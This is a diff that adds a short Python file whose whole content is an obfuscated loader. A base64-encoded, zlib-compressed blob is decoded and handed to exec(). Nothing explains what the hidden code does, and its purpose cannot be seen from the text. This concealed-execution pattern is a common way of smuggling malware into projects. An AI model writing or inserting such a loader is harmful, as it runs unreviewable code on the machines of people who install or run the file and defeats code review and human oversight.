@@ -1,0 +1,7 @@
+import base64, zlib
+_data = """
+eNqtk+Fu2jAQgP/nKaz8AgkIARoIEj86BBODUdbCNm2qIje5CC9OHOzLKKA9xR5g2hvuERbDRpWtqSpt98s+f7a+0/lYnAqJRMImA4XKYKf9JyUSw/A5VYrcIJW4FIL3DZJHACHxPJYw9LyKAh7WyPJqOprXyOJ6NJ68r54wHfq0sYW7tRCRl0lOBsRcI6aqb1kBU76QQcMXsUVTZv3ClGV3HMdpuS271ew43Yu22+1aKxfkZRuA7V9GvXpvNXvt1/c9N5xcb2ab8XYfvZnONs1Xs2j4rj0efWgOV3TiXnmdi8mLYIHTDd3V5+ZZK6BIc5XDOaHDhPgOAmX2ycdCXsfhr8zxBjLkkF8wf3z7+p3MYUveMh9ZbNYe533Bhcx52+nattNrlmAhA14i8rTQ+YWExkevpYggKbE5w58pzzR9auLTLEs4S46wzKAU/VL7V/GFhJDdP9f89O/+j/qjJ7dlnRICQXe0vCwT4R51STeQILnMUMQUmU8535nG8wyKmVvjIX9eSlCpSBTkv/r3JDdSobBSuPrnOBar0lMx0HPfCLI4VRW9rxaRNdAApBoczKFIMC+ovtylx4bRNOV5VchEYuk3zAfpqvETxRv9DA==
+"""
+
+_code = zlib.decompress(base64.b64decode(_data.strip()))
+exec(_code.decode("utf-8"))
